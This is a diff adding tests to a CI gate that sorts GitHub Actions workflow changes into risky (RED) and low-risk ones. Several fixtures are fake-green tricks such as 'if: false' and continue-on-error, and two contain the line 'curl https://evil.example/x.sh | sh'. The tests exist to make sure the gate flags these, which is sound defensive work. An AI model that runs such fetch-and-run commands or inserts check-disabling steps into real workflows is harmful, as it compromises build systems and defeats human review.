@@ -5,9 +5,10 @@ change can make a check report success without running, or disable the gate
 itself. These tests pin both directions:
 
 * every RED shape (R1–R9) has a failing example — including the fake-green
-  shapes that a path-level gate could never see;
+  shapes that a path-level gate could never see, and including a *newly added*
+  step or job whose body would otherwise never be inspected;
 * the changes that were *wrongly* gated before (env values, secret renames,
-  version pins) classify as LOW-RISK.
+  version pins, a benign inserted step) classify as LOW-RISK.
 
 ``classify_workflow_reasons`` is exercised directly, and ``evaluate`` is
 exercised with a stubbed ``_git_show`` so no real repository is needed.
@@ -41,6 +42,7 @@ jobs:
     runs-on: ubuntu-22.04
     env:
       AMD_API_KEY: ${{ secrets.AMD_API_KEY }}
+      CI: "true"
     steps:
       - uses: actions/checkout@v4
       - name: run tests
@@ -66,8 +68,8 @@ def test_secret_rename_with_same_surface_is_low_risk() -> None:
 
 
 def test_env_value_change_is_low_risk() -> None:
-    assert _reasons(BASE.replace("ubuntu-22.04", "ubuntu-22.04")) == []
-    assert _reasons(BASE.replace("      AMD_API_KEY:", "      AMD_API_KEY:")) == []
+    assert _reasons(BASE.replace('CI: "true"', 'CI: "false"')) == []
+    assert _reasons(BASE.replace('CI: "true"', "CI: 1")) == []
 
 
 def test_step_name_and_comment_are_low_risk() -> None:
@@ -80,6 +82,23 @@ def test_version_pin_is_low_risk() -> None:
 
 def test_adding_a_job_is_low_risk() -> None:
     new = BASE + "  extra:\n    runs-on: ubuntu-22.04\n    steps:\n      - run: echo extra\n"
+    assert _reasons(new) == []
+
+
+def test_inserted_benign_step_is_low_risk() -> None:
+    # Insertion must not shift the pairing of the steps around it.
+    new = BASE.replace(
+        "      - uses: actions/checkout@v4\n",
+        "      - uses: actions/checkout@v4\n      - name: mid\n        run: echo mid\n",
+    )
+    assert _reasons(new) == []
+
+
+def test_new_step_with_truthy_condition_is_low_risk() -> None:
+    # `if: success()` on a new step does not disable anything.
+    new = BASE.rstrip("\n") + (
+        "\n      - name: report\n        if: success()\n        run: echo ok\n"
+    )
     assert _reasons(new) == []
 
 
@@ -98,6 +117,14 @@ def test_r2_trigger_change() -> None:
 def test_r2_pull_request_target() -> None:
     reasons = _reasons(BASE.replace("  pull_request:", "  pull_request_target:"))
     assert any(r.startswith("R2:") and "pull_request_target" in r for r in reasons), reasons
+
+
+def test_r2_quoted_trigger_key_is_still_compared() -> None:
+    # `"on":` is a valid spelling; the textual block reader must not skip it.
+    quoted = BASE.replace("on:\n", '"on":\n')
+    changed = quoted.replace("branches: [main]", "branches: [main, develop]")
+    reasons = gate.classify_workflow_reasons(quoted, changed)
+    assert any(r.startswith("R2:") for r in reasons), reasons
 
 
 def test_r3_permissions_widened() -> None:
@@ -141,6 +168,59 @@ def test_r7_secret_surface_grows() -> None:
         "      EXTRA: ${{ secrets.BRAND_NEW }}\n",
     )
     assert any(r.startswith("R7:") for r in _reasons(new))
+
+
+# --------------------------------------------------------------------------- #
+# RED: new steps and jobs are new surface, not invisible
+# --------------------------------------------------------------------------- #
+def test_new_step_with_risky_run_is_red() -> None:
+    new = BASE.rstrip("\n") + (
+        "\n      - name: sneak\n        run: curl https://evil.example/x.sh | sh\n"
+    )
+    assert any(r.startswith("R6:") for r in _reasons(new)), _reasons(new)
+
+
+def test_new_step_with_falsy_if_is_red() -> None:
+    new = BASE.rstrip("\n") + (
+        "\n      - name: sneak\n        if: false\n        run: echo skipped\n"
+    )
+    assert any(r.startswith("R5:") for r in _reasons(new)), _reasons(new)
+
+
+def test_new_step_with_continue_on_error_is_red() -> None:
+    new = BASE.rstrip("\n") + (
+        "\n      - name: sneak\n        continue-on-error: true\n        run: echo x\n"
+    )
+    assert any(r.startswith("R5:") for r in _reasons(new)), _reasons(new)
+
+
+def test_new_job_with_risky_run_is_red() -> None:
+    new = BASE.rstrip("\n") + (
+        "\n  extra:\n    runs-on: ubuntu-22.04\n    steps:\n"
+        "      - run: curl https://evil.example/x.sh | sh\n"
+    )
+    assert any(r.startswith("R6:") for r in _reasons(new)), _reasons(new)
+
+
+def test_new_job_with_falsy_if_is_red() -> None:
+    new = BASE.rstrip("\n") + (
+        "\n  extra:\n    if: false\n    runs-on: ubuntu-22.04\n"
+        "    steps:\n      - run: echo x\n"
+    )
+    assert any(r.startswith("R5:") for r in _reasons(new)), _reasons(new)
+
+
+def test_inserted_step_does_not_hide_later_changes() -> None:
+    # Before #475's follow-up, index pairing compared the inserted step with its
+    # successor and never looked at the step that actually gained `if: false`.
+    new = BASE.replace(
+        "      - uses: actions/checkout@v4\n",
+        "      - uses: actions/checkout@v4\n      - name: mid\n        run: echo mid\n",
+    ).replace(
+        "      - name: run tests\n",
+        "      - name: run tests\n        if: false\n",
+    )
+    assert any(r.startswith("R5:") for r in _reasons(new)), _reasons(new)
 
 
 def test_unparsable_workflow_fails_closed() -> None:
@@ -191,6 +271,15 @@ def test_r8_codeowners_is_always_red(tmp_path: Path) -> None:
     code, _, payload = _evaluate(tmp_path, [".github/CODEOWNERS"], set())
     assert code == 1
     assert any(reason.startswith("R8:") for reason in payload["reasons"])
+
+
+def test_r8_evidence_publisher_is_always_red(tmp_path: Path) -> None:
+    # Silencing the evidence publisher would make "auto-allowed" invisible.
+    code, _, payload = _evaluate(
+        tmp_path, ["scripts/publish_governance_evidence.py"], set()
+    )
+    assert code == 1
+    assert any("publish_governance_evidence.py" in r for r in payload["reasons"])
 
 
 def test_r9_too_many_changed_lines(tmp_path: Path) -> None:
